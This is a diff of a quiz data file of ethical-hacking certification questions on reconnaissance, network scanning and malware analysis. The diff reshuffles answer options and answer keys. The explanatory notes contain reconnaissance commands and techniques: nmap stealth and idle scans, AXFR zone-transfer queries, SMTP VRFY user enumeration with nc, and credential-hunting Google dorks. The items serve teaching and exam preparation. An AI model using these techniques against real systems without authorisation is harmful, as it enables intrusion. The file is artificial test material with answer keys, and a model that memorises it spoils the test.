+     "id_options": [
+      "hping3 (hping3 -S -p 80 -c 5 target_ip)",
+      "Output the results in XML format to a file",
+      "Idle / Zombie Scan (nmap -sI zombie_ip target_ip)",
+      "DNS Zone Transfer (AXFR query over TCP port 53)"
+     ]
     },
     {
      "number": 89,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
-      "What would be the fastest way to perform content enumeration on a given web server by using the Gobuster tool?"
+      "In the Common Vulnerability Scoring System (CVSS) v3.1 severity ratings, what range does medium vulnerability fall in?"
      ],
      "options": [
-      "TCP Connect Scan (nmap -sT)",
-      "Performing content enumeration using a wordlist",
-      "TCP RST packet",
-      "--data-length"
+      "3.0-6.9",
+      "3.9-6.9",
+      "4.0-6.9",
+      "4.0-6.0"
      ],
-     "correct_index": 1,
+     "correct_index": 2,
      "origin": "description",
-     "note": "Performing content enumeration using a wordlist is the fastest way to perform content enumeration on a given web server using the Gobuster tool. This is because a wordlist includes common paths, directories, and files that are likely to exist on the web server, and it is a pre-built list, so there is no need to generate a list on the fly."
+     "note": "In CVSS v3, Medium severity is 4.0 to 6.9. Low is 0.1 to 3.9, High is 7.0 to 8.9 and Critical is 9.0 to 10.0.",
+     "id_options": [
+      "4.0-6.9",
+      "7.0 to 8.9",
+      "0.1 to 3.9",
+      "9.0 to 10.0"
+     ]
     },
     {
      "number": 90,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
-      "Which of the following Google advanced search operators helps an attacker in gathering information about websites that are similar to a specified target URL?"
+      "What would be the fastest way to perform content enumeration on a given web server by using the Gobuster tool?"
      ],
      "options": [
-      "RestrictAnonymous",
-      "theHarvester",
-      "[related:]",
-      "Tracerouting"
+      "Skipping SSL certificate verification during the enumeration",
+      "Performing content enumeration with a brute-force character mask and no wordlist",
+      "Using virtual host mode against the server's IP address",
+      "Performing content enumeration using a wordlist"
      ],
-     "correct_index": 2,
+     "correct_index": 3,
      "origin": "description",
-     "note": "The [related:] operator can be used to find websites that are similar to a specified URL. This can be useful for attackers who are looking to identify other websites that may be associated with a target, such as partners or suppliers, or to identify potential attack vectors that may be present on other websites."
+     "note": "Performing content enumeration using a wordlist is the fastest way to perform content enumeration on a given web server using the Gobuster tool. This is because a wordlist includes common paths, directories, and files that are likely to exist on the web server, and it is a pre-built list, so there is no need to generate a list on the fly.",
+     "id_options": [
+      "TCP Connect Scan (nmap -sT)",
+      "Performing content enumeration using a wordlist",
+      "TCP RST packet",
+      "--data-length"
+     ]
     },
     {
      "number": 91,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
-      "Which is the first step followed by Vulnerability Scanners for scanning a network?"
+      "Which of the following Google advanced search operators helps an attacker in gathering information about websites that are similar to a specified target URL?"
      ],
      "options": [
-      "related:",
-      "Robots.txt",
-      "rpcclient",
-      "Checking if the remote host is alive"
+      "[info:]",
+      "[inurl:]",
+      "[site:]",
+      "[related:]"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "A vulnerability scanner first checks which hosts are alive, then finds open ports and services, and only then tests them for known vulnerabilities."
+     "note": "The [related:] operator can be used to find websites that are similar to a specified URL. This can be useful for attackers who are looking to identify other websites that may be associated with a target, such as partners or suppliers, or to identify potential attack vectors that may be present on other websites.",
+     "id_options": [
+      "RestrictAnonymous",
+      "theHarvester",
+      "[related:]",
+      "Tracerouting"
+     ]
     },
     {
      "number": 92,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
-      "Which file is a rich target to discover the structure of a website during web-server footprinting?"
+      "Which is the first step followed by Vulnerability Scanners for scanning a network?"
      ],
      "options": [
-      "nbtstat",
-      "Robots.txt",
-      "TCP Connect Scan (nmap -sT)",
-      "intext:"
+      "TCP/UDP port scanning",
+      "Firewall detection",
+      "Checking if the remote host is alive",
+      "OS detection"
      ],
-     "correct_index": 1,
+     "correct_index": 2,
      "origin": "description",
-     "note": "The robots.txt file is used to instruct web crawlers and search engine bots about which parts of a website should not be indexed or accessed. However, attackers can use it for web-server footprinting because it often contains valuable information about restricted directories, admin panels, sensitive files, and other important parts of the website structure."
+     "note": "A vulnerability scanner first checks which hosts are alive, then finds open ports and services, and only then tests them for known vulnerabilities.",
+     "id_options": [
+      "related:",
+      "Robots.txt",
+      "rpcclient",
+      "Checking if the remote host is alive"
+     ]
     },
     {
      "number": 93,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
-      "What Google advanced search operator is used by security analysts to locate publicly exposed configuration files, database dumps, or passwords on a specific domain?"
+      "Which file is a rich target to discover the structure of a website during web-server footprinting?"
      ],
      "options": [
-      "TCP SYN Stealth Scan (nmap -sS)",
-      "hping3 -1 192.168.1.x",
-      "Idle / Zombie Scan (-sI)",
-      "filetype: (or ext:) combined with site:"
+      "Document root",
+      "Robots.txt",
+      "domain.txt",
+      "index.html"
      ],
-     "correct_index": 3,
+     "correct_index": 1,
      "origin": "description",
-     "note": "Google Dorking utilizes search operators like site:example.com filetype:sql or site:example.com filetype:env to index sensitive configuration files containing database connection strings, credentials, and private keys accidentally exposed to web crawlers."
+     "note": "The robots.txt file is used to instruct web crawlers and search engine bots about which parts of a website should not be indexed or accessed. However, attackers can use it for web-server footprinting because it often contains valuable information about restricted directories, admin panels, sensitive files, and other important parts of the website structure.",
+     "id_options": [
+      "nbtstat",
+      "Robots.txt",
+      "TCP Connect Scan (nmap -sT)",
+      "intext:"
+     ]
     },
     {
      "number": 94,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
-      "What DNS query requests a complete copy of an organization's DNS database zone file from a target Name Server?"
+      "What Google advanced search operator is used by security analysts to locate publicly exposed configuration files, database dumps, or passwords on a specific domain?"
      ],
      "options": [
-      "hping3 (hping3 -S -p 80 -c 5 target_ip)",
-      "Idle / Zombie Scan (nmap -sI zombie_ip target_ip)",
-      "Output the results in XML format to a file",
-      "DNS Zone Transfer (AXFR query over TCP port 53)"
+      "filetype: (or ext:) combined with site:",
+      "link: combined with info:",
+      "intitle: combined with stocks:",
+      "related: combined with cache:"
      ],
-     "correct_index": 3,
+     "correct_index": 0,
      "origin": "description",
-     "note": "Zone transfers are designed for synchronizing secondary DNS servers with the primary server. If an administrator leaves AXFR requests unauthenticated, an attacker running dig axfr @ns1.target.com target.com retrieves every internal hostname, subdomain, IP mapping, and mail server in a single query."
+     "note": "Google Dorking utilizes search operators like site:example.com filetype:sql or site:example.com filetype:env to index sensitive configuration files containing database connection strings, credentials, and private keys accidentally exposed to web crawlers.",
+     "id_options": [
+      "TCP SYN Stealth Scan (nmap -sS)",
+      "hping3 -1 192.168.1.x",
+      "Idle / Zombie Scan (-sI)",
+      "filetype: (or ext:) combined with site:"
+     ]
     },
     {
      "number": 95,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
-      "What open-source OSINT Python tool automates gathering employee email addresses, employee names, virtual hosts, and open ports from public search engines and PGP key servers?"
+      "What DNS query requests a complete copy of an organization's DNS database zone file from a target Name Server?"
      ],
      "options": [
-      "theHarvester",
-      "filetype: (or ext:) combined with site:",
-      "EXPN",
-      "-A (Aggressive Scan)"
+      "Mail Exchanger Lookup (MX query over UDP port 53)",
+      "DNS Zone Transfer (AXFR query over TCP port 53)",
+      "Recursive Query (A record query over UDP port 53)",
+      "Reverse DNS Lookup (PTR query over UDP port 53)"
      ],
-     "correct_index": 0,
+     "correct_index": 1,
      "origin": "description",
-     "note": "theHarvester queries dozens of public data sources (Google, Bing, LinkedIn, Shodan, DuckDuckGo, PGP servers) to enumerate subdomains, employee email addresses, and names. Penetration testers use this data to map an organization's external attack surface and build phishing targets."
+     "note": "Zone transfers are designed for synchronizing secondary DNS servers with the primary server. If an administrator leaves AXFR requests unauthenticated, an attacker running dig axfr @ns1.target.com target.com retrieves every internal hostname, subdomain, IP mapping, and mail server in a single query.",
+     "id_options": [
+      "hping3 (hping3 -S -p 80 -c 5 target_ip)",
+      "Idle / Zombie Scan (nmap -sI zombie_ip target_ip)",
+      "Output the results in XML format to a file",
+      "DNS Zone Transfer (AXFR query over TCP port 53)"
+     ]
     },
     {
      "number": 96,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
+      "What open-source OSINT Python tool automates gathering employee email addresses, employee names, virtual hosts, and open ports from public search engines and PGP key servers?"
+     ],
+     "options": [
+      "Nikto",
+      "theHarvester",
+      "Hashcat",
+      "Wireshark"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "theHarvester queries dozens of public data sources (Google, Bing, LinkedIn, Shodan, DuckDuckGo, PGP servers) to enumerate subdomains, employee email addresses, and names. Penetration testers use this data to map an organization's external attack surface and build phishing targets.",
+     "id_options": [
+      "theHarvester",
+      "filetype: (or ext:) combined with site:",
+      "EXPN",
+      "-A (Aggressive Scan)"
+     ]
+    },
+    {
+     "number": 97,
+     "category": "Reconnaissance and Ethical Hacking Tools",
+     "stem": [
       "What graphical open-source intelligence link-analysis tool uses 'transforms' to visualize complex relationships between domains, IP addresses, companies, and individuals?"
      ],
      "options": [
+      "Maltego",
+      "Recon-ng",
+      "Wireshark",
+      "Shodan"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Maltego maps relationships between real-world entities. It executes automated transforms to query DNS records, WHOIS data, social media profiles, and company registries, plotting them on an interactive node graph to uncover infrastructure ownership and personnel links.",
+     "id_options": [
       "RestrictAnonymous",
       "Checking if the remote host is alive",
       "Maltego",
       "TCP SYN Stealth Scan (nmap -sS)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Maltego maps relationships between real-world entities. It executes automated transforms to query DNS records, WHOIS data, social media profiles, and company registries, plotting them on an interactive node graph to uncover infrastructure ownership and personnel links."
+     ]
     },
     {
-     "number": 97,
+     "number": 98,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
       "What default Nmap scan technique sends a TCP SYN packet and tears down the connection upon receiving a SYN-ACK by transmitting a RST packet?"
      ],
      "options": [
       "TCP SYN Stealth Scan (nmap -sS)",
-      "-A (Aggressive Scan)",
-      "enum4linux (or enum4linux-ng)",
-      "theHarvester"
+      "TCP Connect Scan (nmap -sT)",
+      "TCP ACK Scan (nmap -sA)",
+      "TCP FIN Scan (nmap -sF)"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "nmap -sS is known as a 'half-open' stealth scan because it never completes the three-way handshake. When the target responds with SYN-ACK (port open), Nmap immediately transmits a RST to tear down the connection before the application layer logs the session."
-    },
-    {
-     "number": 98,
-     "category": "Reconnaissance and Ethical Hacking Tools",
-     "stem": [
-      "What Nmap scan type completes the full TCP three-way handshake (SYN -> SYN-ACK -> ACK), making it usable without administrative/root privileges?"
-     ],
-     "options": [
-      "public (with private commonly used for read-write)",
-      "hping3 -1 192.168.1.x",
-      "TCP Connect Scan (nmap -sT)",
-      "related:"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "When a user runs Nmap without root/administrator privileges, Nmap cannot craft raw sockets. It calls the operating system's standard connect() API call, completing the full three-way handshake. Target services log the completed connection, making -sT noisier than -sS."
+     "note": "nmap -sS is known as a 'half-open' stealth scan because it never completes the three-way handshake. When the target responds with SYN-ACK (port open), Nmap immediately transmits a RST to tear down the connection before the application layer logs the session.",
+     "id_options": [
+      "TCP SYN Stealth Scan (nmap -sS)",
+      "-A (Aggressive Scan)",
+      "enum4linux (or enum4linux-ng)",
+      "theHarvester"
+     ]
     },
     {
      "number": 99,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
-      "What inverse TCP scan sends a packet with the FIN, URG, and PSH flags set, expecting closed ports to reply with a RST and open ports to drop the packet?"
+      "What Nmap scan type completes the full TCP three-way handshake (SYN -> SYN-ACK -> ACK), making it usable without administrative/root privileges?"
      ],
      "options": [
-      "TCP RST packet",
-      "Xmas Tree Scan (nmap -sX)",
-      "RestrictAnonymous",
-      "Masscan"
+      "TCP NULL Scan (nmap -sN)",
+      "TCP SYN Stealth Scan (nmap -sS)",
+      "TCP Connect Scan (nmap -sT)",
+      "TCP Window Scan (nmap -sW)"
      ],
-     "correct_index": 1,
+     "correct_index": 2,
      "origin": "description",
-     "note": "In an Xmas scan, all three flags (FIN, URG, PSH) are turned on, 'lighting the packet up like a Christmas tree'. According to RFC 793, closed ports must reply with a RST, while open/filtered ports silently drop the packet on RFC-compliant operating systems (BSD, Linux)."
+     "note": "When a user runs Nmap without root/administrator privileges, Nmap cannot craft raw sockets. It calls the operating system's standard connect() API call, completing the full three-way handshake. Target services log the completed connection, making -sT noisier than -sS.",
+     "id_options": [
+      "public (with private commonly used for read-write)",
+      "hping3 -1 192.168.1.x",
+      "TCP Connect Scan (nmap -sT)",
+      "related:"
+     ]
     },
     {
      "number": 100,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
-      "What Nmap scan transmits only a TCP ACK packet to map out firewall rules and determine whether ports are filtered or unfiltered?"
+      "What inverse TCP scan sends a packet with the FIN, URG, and PSH flags set, expecting closed ports to reply with a RST and open ports to drop the packet?"
      ],
      "options": [
-      "TCP ACK Scan (nmap -sA)",
-      "enum4linux",
-      "TCP Connect Scan (nmap -sT)",
-      "EXPN"
+      "NULL Scan (nmap -sN)",
+      "Xmas Tree Scan (nmap -sX)",
+      "TCP Maimon Scan (nmap -sM)",
+      "FIN Scan (nmap -sF)"
      ],
-     "correct_index": 0,
+     "correct_index": 1,
      "origin": "description",
-     "note": "An ACK scan does not determine whether a port is open or closed. Both open and closed ports respond with a RST packet when receiving an unsolicited ACK. However, if a stateful firewall blocks the packet, no reply is received (filtered), allowing testers to map firewall filtering rules."
+     "note": "In an Xmas scan, all three flags (FIN, URG, PSH) are turned on, 'lighting the packet up like a Christmas tree'. According to RFC 793, closed ports must reply with a RST, while open/filtered ports silently drop the packet on RFC-compliant operating systems (BSD, Linux).",
+     "id_options": [
+      "TCP RST packet",
+      "Xmas Tree Scan (nmap -sX)",
+      "RestrictAnonymous",
+      "Masscan"
+     ]
     },
     {
      "number": 101,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
+      "What Nmap scan transmits only a TCP ACK packet to map out firewall rules and determine whether ports are filtered or unfiltered?"
+     ],
+     "options": [
+      "TCP Connect Scan (nmap -sT)",
+      "TCP SYN Scan (nmap -sS)",
+      "TCP ACK Scan (nmap -sA)",
+      "UDP Scan (nmap -sU)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "An ACK scan does not determine whether a port is open or closed. Both open and closed ports respond with a RST packet when receiving an unsolicited ACK. However, if a stateful firewall blocks the packet, no reply is received (filtered), allowing testers to map firewall filtering rules.",
+     "id_options": [
+      "TCP ACK Scan (nmap -sA)",
+      "enum4linux",
+      "TCP Connect Scan (nmap -sT)",
+      "EXPN"
+     ]
+    },
+    {
+     "number": 102,
+     "category": "Reconnaissance and Ethical Hacking Tools",
+     "stem": [
       "What stealthy Nmap scan uses an idle third-party host with predictable IP ID sequence increments (a 'Zombie') to scan a target without sending a single packet from the attacker's real IP?"
      ],
      "options": [
+      "Spoofed Source Scan (nmap -S spoof_ip target_ip)",
+      "Decoy Scan (nmap -D decoy_ip target_ip)",
+      "FTP Bounce Scan (nmap -b ftp_host target_ip)",
+      "Idle / Zombie Scan (nmap -sI zombie_ip target_ip)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "The Idle scan exploits predictable IP identification (IP ID) sequencing on an idle machine. By monitoring whether the Zombie's IP ID increments by 1 (port closed) or 2 (port open, because the target sent SYN-ACK to Zombie and Zombie replied with RST), the attacker learns port states with 100% blind anonymity.",
+     "id_options": [
       "Output the results in XML format to a file",
       "DNS Zone Transfer (AXFR query over TCP port 53)",
       "Idle / Zombie Scan (nmap -sI zombie_ip target_ip)",
       "hping3 (hping3 -S -p 80 -c 5 target_ip)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "The Idle scan exploits predictable IP identification (IP ID) sequencing on an idle machine. By monitoring whether the Zombie's IP ID increments by 1 (port closed) or 2 (port open, because the target sent SYN-ACK to Zombie and Zombie replied with RST), the attacker learns port states with 100% blind anonymity."
+     ]
     },
     {
-     "number": 102,
+     "number": 103,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
       "What command-line packet crafting utility allows security testers to send custom TCP/UDP/ICMP packets with arbitrary flags and timing intervals?"
      ],
      "options": [
       "hping3 (hping3 -S -p 80 -c 5 target_ip)",
-      "DNS Zone Transfer (AXFR query over TCP port 53)",
-      "Output the results in XML format to a file",
-      "Idle / Zombie Scan (nmap -sI zombie_ip target_ip)"
+      "tcpdump (tcpdump -i eth0 port 80)",
+      "traceroute (traceroute -p 80 target_ip)",
+      "netcat (nc -vz target_ip 80)"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "hping3 is a network security tool used for firewall testing, tracerouting, and manual TCP flag manipulation. Testers use it to test MTU fragmentation (-f), forge source IP addresses (-a), and test firewall rule responses with exact packet crafting."
-    },
-    {
-     "number": 103,
-     "category": "Reconnaissance and Ethical Hacking Tools",
-     "stem": [
-      "What is the default read-only community string frequently left unchanged in SNMPv1 and SNMPv2c deployments on network routers and switches?"
-     ],
-     "options": [
-      "Passive reconnaissance",
-      "<1C>",
-      "EXPN",
-      "public (with private commonly used for read-write)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "SNMP community strings act as cleartext passwords. If an administrator leaves the default community string public active on UDP port 161, an attacker running snmpwalk can enumerate running processes, routing tables, network interfaces, and system usernames."
+     "note": "hping3 is a network security tool used for firewall testing, tracerouting, and manual TCP flag manipulation. Testers use it to test MTU fragmentation (-f), forge source IP addresses (-a), and test firewall rule responses with exact packet crafting.",
+     "id_options": [
+      "hping3 (hping3 -S -p 80 -c 5 target_ip)",
+      "DNS Zone Transfer (AXFR query over TCP port 53)",
+      "Output the results in XML format to a file",
+      "Idle / Zombie Scan (nmap -sI zombie_ip target_ip)"
+     ]
     },
     {
      "number": 104,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
-      "What security model introduced in SNMPv3 provides both cryptographic encryption (privacy) and cryptographic authentication?"
+      "What is the default read-only community string frequently left unchanged in SNMPv1 and SNMPv2c deployments on network routers and switches?"
      ],
      "options": [
+      "secret (with manager commonly used for read-write)",
       "public (with private commonly used for read-write)",
-      "theHarvester",
-      "Maltego",
-      "authPriv (Authentication and Privacy)"
+      "default (with guest commonly used for read-write)",
+      "admin (with root commonly used for read-write)"
      ],
-     "correct_index": 3,
+     "correct_index": 1,
      "origin": "description",
-     "note": "SNMPv3 introduces three security levels: 1) noAuthNoPriv (unauthenticated cleartext), 2) authNoPriv (HMAC authentication with MD5/SHA, but unencrypted payload), and 3) authPriv (HMAC authentication combined with DES/AES payload encryption), resolving SNMP cleartext sniffing risks."
+     "note": "SNMP community strings act as cleartext passwords. If an administrator leaves the default community string public active on UDP port 161, an attacker running snmpwalk can enumerate running processes, routing tables, network interfaces, and system usernames.",
+     "id_options": [
+      "Passive reconnaissance",
+      "<1C>",
+      "EXPN",
+      "public (with private commonly used for read-write)"
+     ]
     },
     {
      "number": 105,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
-      "What Perl script is widely used by penetration testers to automate the enumeration of Windows and Samba systems via SMB null sessions?"
+      "What security model introduced in SNMPv3 provides both cryptographic encryption (privacy) and cryptographic authentication?"
      ],
      "options": [
-      "--data-length",
-      "enum4linux (or enum4linux-ng)",
-      "rpcclient",
-      "Checking if the remote host is alive"
+      "authPriv (Authentication and Privacy)",
+      "noAuthNoPriv (No Authentication, No Privacy)",
+      "authNoPriv (Authentication without Privacy)",
+      "Community-Based (Cleartext Community String)"
      ],
-     "correct_index": 1,
+     "correct_index": 0,
      "origin": "description",
-     "note": "enum4linux wraps utilities like smbclient, rpcclient, and nmblookup. It connects to port 445/139 to enumerate password policies, user lists, group memberships, active shares, and domain sids via anonymous or authenticated null sessions."
+     "note": "SNMPv3 introduces three security levels: 1) noAuthNoPriv (unauthenticated cleartext), 2) authNoPriv (HMAC authentication with MD5/SHA, but unencrypted payload), and 3) authPriv (HMAC authentication combined with DES/AES payload encryption), resolving SNMP cleartext sniffing risks.",
+     "id_options": [
+      "public (with private commonly used for read-write)",
+      "theHarvester",
+      "Maltego",
+      "authPriv (Authentication and Privacy)"
+     ]
     },
     {
      "number": 106,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
+      "What Perl script is widely used by penetration testers to automate the enumeration of Windows and Samba systems via SMB null sessions?"
+     ],
+     "options": [
+      "enum4linux (or enum4linux-ng)",
+      "smtp-user-enum",
+      "nbtstat (or nbtscan)",
+      "snmpwalk (or snmp-check)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "enum4linux wraps utilities like smbclient, rpcclient, and nmblookup. It connects to port 445/139 to enumerate password policies, user lists, group memberships, active shares, and domain sids via anonymous or authenticated null sessions.",
+     "id_options": [
+      "--data-length",
+      "enum4linux (or enum4linux-ng)",
+      "rpcclient",
+      "Checking if the remote host is alive"
+     ]
+    },
+    {
+     "number": 107,
+     "category": "Reconnaissance and Ethical Hacking Tools",
+     "stem": [
       "What SMTP command can be sent to a mail server to verify whether a specific username exists without actually delivering an email message?"
      ],
      "options": [
+      "EXPN (Expand)",
+      "HELO (Hello)",
+      "VRFY (Verify)",
+      "DATA (Message Body)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The SMTP protocol defines VRFY to verify user existence and EXPN to expand mailing lists. If mail servers do not disable these commands, an attacker connects to port 25 (nc target 25) and loops through a wordlist (VRFY root, VRFY admin) to harvest valid user accounts.",
+     "id_options": [
       "VRFY (Verify)",
       "authPriv (Authentication and Privacy)",
       "EXPN",
       "enum4linux (or enum4linux-ng)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "The SMTP protocol defines VRFY to verify user existence and EXPN to expand mailing lists. If mail servers do not disable these commands, an attacker connects to port 25 (nc target 25) and loops through a wordlist (VRFY root, VRFY admin) to harvest valid user accounts."
+     ]
     }
    ]
   },
@@ -4456,14 +4994,20 @@ window.DESCRIPTION_SOURCE = {
       "In Phase 4 of ethical hacking (Maintaining Access), what component is installed to allow an attacker covert, persistent remote control across reboots?"
      ],
      "options": [
+      "Remote Access Trojan (RAT) / Backdoor",
+      "Log Wiper / Timestamp Modifier",
+      "Port Scanner / Banner Grabber",
+      "Packet Sniffer / Protocol Analyzer"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "RATs and backdoors are deployed in Phase 4 to maintain persistent remote administrative access over compromised hosts.",
+     "id_options": [
       "IoT trojans",
       "Remote Access Trojan (RAT) / Backdoor",
       "Botnet",
       "Detection"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "RATs and backdoors are deployed in Phase 4 to maintain persistent remote administrative access over compromised hosts."
+     ]
     },
     {
      "number": 100,
@@ -4472,14 +5016,20 @@ window.DESCRIPTION_SOURCE = {
       "What static analysis tool developed by the NSA provides an open-source reverse engineering framework for disassembling and decompiling executable binaries?"
      ],
      "options": [
+      "OllyDbg",
+      "Ghidra",
+      "IDA Pro",
+      "x64dbg"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Ghidra is the NSA-developed open-source software reverse engineering suite used for disassembling and decompiling binaries.",
+     "id_options": [
       "E-Banking trojans",
       "File-extension virus",
       "Ghidra",
       "Torrent"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Ghidra is the NSA-developed open-source software reverse engineering suite used for disassembling and decompiling binaries."
+     ]
     },
     {
      "number": 101,
@@ -4488,14 +5038,20 @@ window.DESCRIPTION_SOURCE = {
       "What utility from the Sysinternals suite allows malware analysts to monitor real-time file system, registry, and process/thread activity during dynamic malware execution?"
      ],
      "options": [
+      "Process Explorer",
+      "Process Monitor (ProcMon)",
+      "Autoruns",
+      "TCPView"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Process Monitor (ProcMon) is a Sysinternals utility that captures real-time registry, file system, process, and thread activity.",
+     "id_options": [
       "Spam emails",
       "Payload",
       "Process Monitor (ProcMon)",
       "Spear-phishing sites"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Process Monitor (ProcMon) is a Sysinternals utility that captures real-time registry, file system, process, and thread activity."
+     ]
     },
     {
      "number": 102,
@@ -4504,14 +5060,20 @@ window.DESCRIPTION_SOURCE = {
       "Which phase of the virus execution lifecycle occurs when the virus remains inactive, waiting for a specific trigger condition (such as a calendar date)?"
      ],
      "options": [
+      "Triggering Phase",
+      "Execution Phase",
+      "Propagation Phase",
+      "Dormant Phase"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "During the Dormant Phase, the virus is idle and unactivated until a specific trigger condition is reached.",
+     "id_options": [
       "Malicious websites",
       "Dormant Phase",
       "Dropper",
       "Drive-by downloads"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "During the Dormant Phase, the virus is idle and unactivated until a specific trigger condition is reached."
+     ]
     },
     {
      "number": 103,
@@ -4520,14 +5082,20 @@ window.DESCRIPTION_SOURCE = {
       "What rule definition format is widely used by threat intelligence analysts to classify malware samples by defining text/hex patterns and conditions?"
      ],
      "options": [
+      "YARA Rules",
+      "STIX Objects",
+      "Snort Rules",
+      "Sigma Rules"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "YARA rules allow malware researchers to identify and classify malware based on textual or binary patterns.",
+     "id_options": [
       "Spam emails",
       "Principle of Least Privilege",
       "YARA Rules",
       "Backdoor trojans"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "YARA rules allow malware researchers to identify and classify malware based on textual or binary patterns."
+     ]
     },
     {
      "number": 104,
@@ -4536,14 +5104,20 @@ window.DESCRIPTION_SOURCE = {
       "What magic byte signature identifies the beginning of a Windows Portable Executable (PE) DOS header?"
      ],
      "options": [
+      "PE (0x4550)",
+      "MZ (0x5A4D)",
+      "ELF (0x7F454C46)",
+      "PK (0x504B)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Windows PE executable files always start with the magic bytes MZ (0x5A4D), representing Mark Zbikowski, the designer of the MS-DOS executable format.",
+     "id_options": [
       "Security awareness training",
       "MZ (0x5A4D)",
       "YARA Rules",
       "Dormant Phase"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Windows PE executable files always start with the magic bytes MZ (0x5A4D), representing Mark Zbikowski, the designer of the MS-DOS executable format."
+     ]
     },
     {
      "number": 105,
@@ -4552,14 +5126,20 @@ window.DESCRIPTION_SOURCE = {
       "What component is specifically designed to combine a legitimate utility binary and a malicious Trojan executable into a single installer package?"
      ],
      "options": [
+      "Crypter",
+      "Binder",
+      "Exploit Kit",
+      "Packer"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Binders merge multiple files into a single installer so that running the clean program simultaneously executes the hidden malware payload.",
+     "id_options": [
       ".rsrc",
       "Service protocol trojans",
       "Binder",
       "Black hat search engine optimization"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Binders merge multiple files into a single installer so that running the clean program simultaneously executes the hidden malware payload."
+     ]
     },
     {
      "number": 106,
@@ -4568,14 +5148,20 @@ window.DESCRIPTION_SOURCE = {
       "What dynamic analysis utility allows analysts to take a registry snapshot before executing malware and compare it against a post-execution snapshot?"
      ],
      "options": [
+      "Wireshark",
+      "RegShot",
+      "Process Monitor",
+      "Dependency Walker"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "RegShot is a open-source registry comparison utility that highlights registry keys added, modified, or deleted by malware.",
+     "id_options": [
       "YARA Rules",
       "Website compromise",
       "Remote Grab",
       "RegShot"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "RegShot is a open-source registry comparison utility that highlights registry keys added, modified, or deleted by malware."
+     ]
     },
     {
      "number": 107,
@@ -4584,14 +5170,20 @@ window.DESCRIPTION_SOURCE = {
       "What PE file section contains the compiled executable assembly code instructions?"
      ],
      "options": [
+      ".data",
+      ".text",
+      ".rsrc",
+      ".rdata"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "The .text section of a PE header contains the executable CPU instructions.",
+     "id_options": [
       "Multipartite viruses",
       "Shell virus",
       ".text",
       "YARA Rules"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "The .text section of a PE header contains the executable CPU instructions."
+     ]
     },
     {
      "number": 108,
@@ -4600,14 +5192,20 @@ window.DESCRIPTION_SOURCE = {
       "Which malware type relies on Command-and-Control (C2) servers to orchestrate large-scale Distributed Denial-of-Service (DDoS) attacks using compromised zombie hosts?"
      ],
      "options": [
+      "Rootkit",
+      "Logic Bomb",
+      "Spyware",
+      "Botnet"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Botnets consist of networks of compromised hosts (\"zombies\") controlled by a Botmaster via C2 channels to execute DDoS attacks or spam.",
+     "id_options": [
       "Botnet",
       "Packer",
       "Cavity virus",
       "Transient virus"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Botnets consist of networks of compromised hosts (\"zombies\") controlled by a Botmaster via C2 channels to execute DDoS attacks or spam."
+     ]
     },
     {
      "number": 109,
@@ -4616,14 +5214,20 @@ window.DESCRIPTION_SOURCE = {
       "What open-source executable packer is frequently used to compress PE files using the syntax upx -d packed.exe?"
      ],
      "options": [
+      "PEiD",
+      "UPX",
+      "VMProtect",
+      "Themida"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "UPX (Ultimate Packer for eXecutables) is a widely used open-source executable packer. -d unpacks the file.",
+     "id_options": [
       "UPX",
       "Spear-phishing sites",
       "Process Hollowing (Process Replacement)",
       "Keylogger"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "UPX (Ultimate Packer for eXecutables) is a widely used open-source executable packer. -d unpacks the file."
+     ]
     },
